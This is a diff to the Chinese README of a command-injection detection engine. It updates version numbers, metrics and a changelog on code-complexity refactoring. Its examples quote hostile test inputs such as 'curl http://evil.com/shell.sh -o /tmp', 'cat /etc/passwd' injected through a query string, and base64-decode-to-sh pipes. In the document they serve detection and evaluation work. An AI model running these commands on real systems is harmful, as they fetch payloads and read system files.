@@ -1,4 +1,4 @@
-# cmdi — 高性能命令注入检测引擎（V3.5.1 流式语义事实层 + 纯命令内核 + WAF 适配层）
+# cmdi — 高性能命令注入检测引擎（V3.5.2 流式语义事实层 + 纯命令内核 + WAF 适配层）
 
 针对原始设计文档（`cmdi_v2_shell.md`）的**审查 + 修复 + 分层落地实现 + 评测**。先看结论与缺陷清单：`AUDIT.md`；先看实测指标：`results/report.md`；市场级别与检测效果评估：`ASSESSMENT.md`；后续路线与排期：`ROADMAP.md`。
 
@@ -8,11 +8,12 @@
 | :--- | :--- |
 | 原文方案 | 架构可行（流式迷你 Shell 解析 + 2-bit 权重表 + 16×16 邻接矩阵 + 作用域隔离抑制），但缺 437 条规则数据、FPR/TPR 评测、阈值口径与前置契约 |
 | 原文实现 | 确认 **18 项缺陷**（P0×2：超长 Token 解析器**死循环 DoS**、128 Token/4096 B **静默截断绕过**；P1×6；P2×10） |
-| 同语料对照（292 条，阈值 60） | 原文 demo：TPR **40.6%** / FPR **3.3%** / 1 例死循环 → V3.5.1：TPR **100%（170/170）** / FPR **0.0%（0/122）** / 0 死循环 |
+| 同语料对照（292 条，阈值 60） | 原文 demo：TPR **40.6%** / FPR **3.3%** / 1 例死循环 → V3.5.2：TPR **100%（170/170）** / FPR **0.0%（0/122）** / 0 死循环 |
 | 困难正常样本（90 条：代码/SQL/日志/URL/中文等） | 误报 **0/90（0.0%）**（修复前 4/90 = 4.4%；`corpus/benign_hard.tsv`） |
 | Stage A 语法/方言对抗（35 条全恶意） | 命中 **35/35（100%）**（保留字/赋值/子壳/ANSI-C 八进制/变量拼接/cmd 方言/`-enc` 载荷解码递归） |
 | 内存 / 延迟（实测） | 437 条规则独立规则包 `rules/cmdi_rules.blob` **19,088 B（18.64 KiB）**；平均 **~0.40–0.50 µs/eval**（`-O2`，混合长度语料，单线程，≤1 µs 预算；含 V3.5 语义事实层开销） |
 | 健壮性 | ASan/UBSan 全语料 + 30 万随机输入 + 规则包加载器随机负向测试通过；自测 **61 条正例 + 7 条规则包完整性**用例通过 |
+| 可维护性（V3.5.2） | 405 个 C 函数，**圈复杂度全部 ≤ 16**（`CC>16` 0 个，均值 6.45，最高 16；改造前 37 个超限，最高 56）；同义实现按字符/情形查表分派与公共助手收敛（`LEX_TBL`、`strip_eol`/`split_tsv3`、`scan_hex2`/`scan_oct3` 等） |
 | **职责边界** | **引擎库 `libcmdi` 只做命令串检查**（parser + engine + ruleset，零协议依赖）；HTTP 取参/URL·JSON 解码/请求汇总属 WAF 框架层，参考实现在 `waf/cmdi_http.c`（独立 `libcmdi_http.a`），不编入引擎库 |
 
 > 评测为**自建、单标注**语料，用于证明相对原文的修复有效性与缺陷敏感度，不替代上线前用真实流量负样本做的阈值再校准（详见 `AUDIT.md` §3 局限）。
@@ -313,3 +314,13 @@ curl -i 'http://127.0.0.1:8080/?q=1%3Bcat%20%2Fetc%2Fpasswd'   # 403, score=125
 2. **`/tmp` 无尾斜杠路径协同**：`classify_arg()` 原要求 `/tmp/`、`/var/tmp/`、`/dev/shm/` 带子路径，精确目录 `/tmp` 等落为 `ARG_PLAIN`；现精确目录同样归为 `ARG_PATH_TMP`，`arg_tier_floor()` 对目录本身给 1 档（`ls /tmp` 仍 23 分不误报）、目录下路径给 2 档。`wget http://evil.com/x -P /tmp`、`curl http://evil.com/x -o /tmp` 触发 `SEMANTIC_DOWNLOAD_LAND`=110（原 58），`curl http://evil.com/shell.sh -o /tmp`=125。
 3. **管道字面量解码链扩展**：原只识别 `echo/printf → base64 -d → 解释器`。现解码器识别扩至 `base64` 选项簇（`-di`/`-D`/`--decode`，排除文件入参）、`xxd -r`（连续十六进制与 xxd 转储行，新增 `hex_decode_text()` 与 `CMDI_SYN_HEX_DECODE` bit 11）、`openssl enc -d -base64` / `openssl base64 -d`（排除 `-in` 文件输入）、解释器内联 `-c` 脚本读 stdin 并 base64 解码（python `b64decode` / perl `decode_base64($_)` / node `"base64"`+`readFileSync(0` / ruby `decode64` / php `base64_decode`，判据 `inline_b64_hint()`）；生产端 `printf` 支持格式串渲染（`%s`/`%b`/宽度精度、`%%`、缺省参数与格式回绕，`printf '%s\n' <b64> | base64 -d | sh` 与 `printf %s ...` 均能还原）与 `echo` 选项簇（`-ne`/`-en`）；新增无启发式反转义 `unescape_simple()`（`%b` 与格式字面量用）。解码后的字面量继续传给下游解释器按脚本递归（`PIPE_LITERAL_SCRIPT`）。
 4. **验证**：`make all` 零警告；`make test`（selftest **61+7**，新增 8 条：裸 `id`/裸 `whoami`/`js` 不豁免、`wget -P /tmp`、`ls /tmp` 对照、`xxd -r`/`openssl`/`printf '%s'`/内联 python 解码管道，服务 15 项）通过；`make eval`：自建 292 语料 TPR **170/170 = 100%**（原 168/170，`standalone` 11/11）、FPR **0/122**、语法对抗 35/35、困难正常 0/90、延迟 ~0.45 µs/eval；`make asan`（ASan/UBSan + 30 万 fuzz + 10 万 HTTP fuzz）通过；BlazeHTTP 全量 33,877 文件 0 error：阈值 60 白样本误报 **0/33,219**、阈值 50 99、阈值 40 **109**（均与 V3.5 一致）、黑样本命中 46→**47/658**、命令注入子集 **41/41 = 100%**；共享库仍导出 9 个符号。
+
+### 9.9 V3.5.2 圈复杂度治理与复用收敛（2027-01-01）
+版本 **3.5.2（API 4，blob v3 不变）**；规则包与检测语义完全不变（437 条 / 19,088 B / `checksum=0xb50f85a5`）。
+
+1. **治理口径**：以 `python3 -m lizard -l c --csv src waf service benchmark examples` 统计（CCN = 圈复杂度），要求全仓 C 函数 `CCN ≤ 16`。改造前 37 个函数超限（最高 `handle_conn` 56、`main` 55、`chunked_scan` 32、`loadgen main` 31、`read_response` 22、`eval_stream` 等）；改造后 **405 个函数 0 个超限**，均值 6.45，最高 16。
+2. **分派表替代长条件链**：解析器 `lex_next`/`lex_plain` 收敛为 `LEX_TBL[256]` + `PLAIN_TBL` 查表（`lex_next` 约 6 CCN）；分类器路径/URL/选项判断拆为纯函数（`classify_unix_path`、`is_exec_option`、`url_has_exec_ext` 等）。
+3. **公共助手复用/去重**：`cmdi_cli.c` 增加 `strip_eol`/`split_tsv3` 并由 selftest/TSV/bench 共用；`cmdi_decode.c` 的 `scan_hex2`/`scan_oct3` 同时服务 `unescape_simple` 与 `decode_backslash_escapes`；`printf` 宽度/精度共用 `pfmt_skip_digits`；引擎/适配层按阶段拆纯函数（`eval_cmd_word` / `eval_arg_word` / `flush_unit` / `conn_*` / `http_*`）。
+4. **服务与基准拆分**：`cmdi_wafd.c` 的 `handle_conn` 拆为 `conn_read_head`/`conn_parse_head`/`conn_read_body`/`conn_dispatch`（及 `conn_control`/`conn_block`/`conn_forward`/`conn_pass_local`），`chunked_scan` 拆为 `crlf_find`/`chunk_hex_parse`/`chunk_trailer_done`，`main` 拆为参数表驱动解析（`opt_lookup`/`opt_apply`/`wafd_parse_args`）与 `wafd_serve`/`wafd_shutdown`；`loadgen.c` 的 `read_response` 与 `main` 拆为 `resp_head_end`/`resp_status`/`resp_content_length` 与 `lg_parse_args`/`lg_spawn`/`lg_join`/`lg_report`。
+5. **回归中发现并修复**：`lex_delayed_var` 拆表后对未闭合 `!` 未推进 `pos` 导致含 `!` 的普通文本死循环；已改为回退普通字符 `!` 并推进，整份 292 语料批量执行恢复毫秒级。
+6. **验证**：`make all` 零警告；`make test`（selftest 61+7、服务 15 项）通过；`make eval` TPR **170/170**、FPR 0/122、adv 35/35、hard 0/90、~450 ns/eval；`make asan`（ASan/UBSan + 30 万 fuzz + 10 万 HTTP fuzz）通过；BlazeHTTP 全量 33,877 文件 0 error：th60 whiteFP **0/33,219**、th50 99、th40 109、blackTP 47/658、cmd **41/41**；共享库仍导出 9 个符号。
